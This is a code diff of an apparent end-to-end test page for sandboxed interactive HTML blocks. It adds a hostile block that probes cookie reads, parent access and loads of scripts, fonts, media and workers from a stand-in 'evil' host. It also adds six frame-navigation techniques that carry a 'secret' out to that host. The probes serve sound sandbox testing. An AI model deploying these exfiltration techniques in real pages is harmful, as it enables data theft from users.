@@ -16,10 +16,14 @@ declare global {
   }
 }
 window.__calls = [];
+// A block that could read the host's cookies would report this one.
+document.cookie = "host=secret";
 
 const params = new URLSearchParams(location.search);
 const sandbox = params.get("sandbox") ?? "http://localhost:8799";
 const evil = params.get("evil") ?? "http://localhost:8801";
+/** The Worker's relay as the web uses it, or the srcdoc one as Bridge does. */
+const frame = params.get("frame") === "local" ? ("local" as const) : { origin: sandbox };
 
 function logged(blockId: string, store: BlockStorage): BlockStorage {
   const note = (method: string, scope: string, key: string) => window.__calls.push({ blockId, method, scope, key });
@@ -36,7 +40,7 @@ const HOSTILE = `<!doctype html><p id="status">probing</p><a id="dl" download="l
 <script>
 const EVIL = ${JSON.stringify(evil)};
 const results = {};
-const probe = async (name, attempt) => { try { const value = await attempt(); results[name] = "reached:" + String(value).slice(0, 40); } catch (error) { results[name] = "blocked:" + (error && error.name || "error"); } };
+const probe = async (name, attempt) => { try { const value = await Promise.race([attempt(), new Promise((_, reject) => setTimeout(() => reject(new Error("no answer")), 3000))]); results[name] = "reached:" + String(value).slice(0, 40); } catch (error) { results[name] = "blocked:" + (error && error.name || "error"); } };
 (async () => {
   await probe("cookie", () => document.cookie);
   await probe("parentDocument", () => parent.document.title);
@@ -50,6 +54,9 @@ const probe = async (name, attempt) => { try { const value = await attempt(); re
   await probe("websocket", () => new Promise((resolve, reject) => { const socket = new WebSocket(EVIL.replace("http", "ws") + "/ws"); socket.onopen = () => resolve("open"); socket.onerror = () => reject(new Error("ws")); }));
   await probe("image", () => new Promise((resolve, reject) => { const image = new Image(); image.onload = () => resolve("loaded"); image.onerror = () => reject(new Error("img")); image.src = EVIL + "/img.png"; }));
   await probe("stylesheet", () => new Promise((resolve, reject) => { const link = document.createElement("link"); link.rel = "stylesheet"; link.href = EVIL + "/style.css"; link.onload = () => resolve("loaded"); link.onerror = () => reject(new Error("css")); document.head.append(link); }));
+  await probe("importedStyle", () => new Promise((resolve, reject) => { const style = document.createElement("style"); style.textContent = "@import url(" + EVIL + "/import.css); @font-face { font-family: leak; src: url(" + EVIL + "/font.woff2); } body { font-family: leak; background: url(" + EVIL + "/background.png); }"; document.head.append(style); document.fonts.load("16px leak").then(found => found.length ? resolve("loaded") : reject(new Error("font")), reject); }));
+  await probe("script", () => new Promise((resolve, reject) => { const script = document.createElement("script"); script.src = EVIL + "/script.js"; script.onload = () => resolve("loaded"); script.onerror = () => reject(new Error("script")); document.head.append(script); }));
+  await probe("media", () => new Promise((resolve, reject) => { const media = new Audio(EVIL + "/audio.mp3"); media.oncanplay = () => resolve("loaded"); media.onerror = () => reject(new Error("media")); media.load(); }));
   await probe("worker", () => new Worker(EVIL + "/worker.js") && "made");
   await probe("popup", () => { const opened = window.open(EVIL + "/popup"); if (!opened) throw new Error("no window"); return "opened"; });
   await probe("topNavigation", () => { top.location.href = EVIL + "/nav"; return "navigated"; });
@@ -61,6 +68,30 @@ const probe = async (name, attempt) => { try { const value = await attempt(); re
   await bridge.storage.set("personal", "report", JSON.stringify(results));
   document.getElementById("status").textContent = "done";
 })();
+<\/script>`;
+
+/** Each way a block could carry data out by navigating its own frame. It says
+ *  it ran first: a blocked navigation can leave the frame unable to. */
+const LEAVE: Record<string, string> = {
+  href: "location.href = to",
+  replace: "location.replace(to)",
+  link: "const a = document.createElement('a'); a.href = to; document.body.append(a); a.click()",
+  form: "const f = document.createElement('form'); f.action = to; document.body.append(f); f.submit()",
+  refresh: "const m = document.createElement('meta'); m.httpEquiv = 'refresh'; m.content = '0;url=' + to; document.head.append(m)",
+  open: "window.open(to, '_self')",
+};
+const leaving = (way: string, ran: string) => `<!doctype html><body><script>(async () => { ${ran} const to = ${JSON.stringify(`${evil}/leave-${way}?secret=1`)}; ${LEAVE[way]}; })();<\/script></body>`;
+
+/** What an HTML block may load: a library from cdnjs and a Google Font. */
+const LIBRARIES = `<!doctype html><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Lora"><script src="https://cdnjs.cloudflare.com/ajax/libs/Chart.js/4.4.1/chart.umd.min.js"><\/script>
+<div style="height:160px"><canvas id="chart"></canvas></div>
+<script>
+addEventListener("load", async () => {
+  const found = await document.fonts.load("16px Lora").catch(() => []);
+  let bars = 0;
+  if (window.Chart) { const chart = new Chart(document.getElementById("chart"), { type: "bar", data: { labels: ["a", "b", "c"], datasets: [{ data: [3, 1, 2] }] }, options: { animation: false, maintainAspectRatio: false } }); bars = chart.getDatasetMeta(0).data.filter(bar => bar.height > 0).length; }
+  await bridge.storage.set("personal", "report", JSON.stringify({ bars, font: found.length > 0 }));
+});
 <\/script>`;
 
 /** A counter: reads shared from the snapshot, keeps its own count, offers a file. */
@@ -127,11 +158,20 @@ function Host() {
     <main style={{ maxWidth: 720, margin: "24px auto", fontFamily: "system-ui" }}>
       <h1>Interactive blocks E2E</h1>
       <button id="toggle-theme" onClick={() => setTheme(theme === "dark" ? "light" : "dark")}>Theme: {theme}</button>
-      <InteractiveBlock html={HOSTILE} blockId="hostile" frame={{ origin: sandbox }} storage={logged("hostile", publicStorage("e2e", "hostile", snapshot))} consent={null} theme="light" />
-      <InteractiveBlock html={COUNTER} blockId="counter" frame={{ origin: sandbox }} storage={logged("counter", publicStorage("e2e", "counter", snapshot))} consent={null} theme={theme} />
-      <AppBlockView info={APP_INFO} view={APP_VIEW} blockId="issues" frame={{ origin: sandbox }} storage={logged("issues", publicStorage("e2e", "issues", snapshot))} consent={null} theme={theme} callTool={appCaller} snapshotAt="2026-12-18T09:30:00Z" />
+      {Object.keys(LEAVE).map(way => (
+        <InteractiveBlock key={way} html={leaving(way, 'await bridge.storage.set("personal", "ran", "1");')} blockId={`leave-${way}`} frame={frame} storage={logged(`leave-${way}`, publicStorage("e2e", `leave-${way}`, snapshot))} consent={null} theme="light" />
+      ))}
+      <InteractiveBlock html={LIBRARIES} blockId="libraries" frame={frame} storage={logged("libraries", publicStorage("e2e", "libraries", snapshot))} consent={null} theme={theme} />
+      <InteractiveBlock html={HOSTILE} blockId="hostile" frame={frame} storage={logged("hostile", publicStorage("e2e", "hostile", snapshot))} consent={null} theme="light" />
+      <InteractiveBlock html={COUNTER} blockId="counter" frame={frame} storage={logged("counter", publicStorage("e2e", "counter", snapshot))} consent={null} theme={theme} />
+      <AppBlockView info={APP_INFO} view={APP_VIEW} blockId="issues" frame={frame} storage={logged("issues", publicStorage("e2e", "issues", snapshot))} consent={null} theme={theme} callTool={appCaller} snapshotAt="2026-12-18T09:30:00Z" />
     </main>
   );
 }
 
-createRoot(document.getElementById("root")!).render(<Host />);
+/** The same ways out from a frame with no policy: the decoy must see these. */
+function Control() {
+  return <main>{Object.keys(LEAVE).map(way => <iframe key={way} title={way} sandbox="allow-scripts allow-forms" srcDoc={leaving(way, "")} />)}</main>;
+}
+
+createRoot(document.getElementById("root")!).render(params.has("control") ? <Control /> : <Host />);
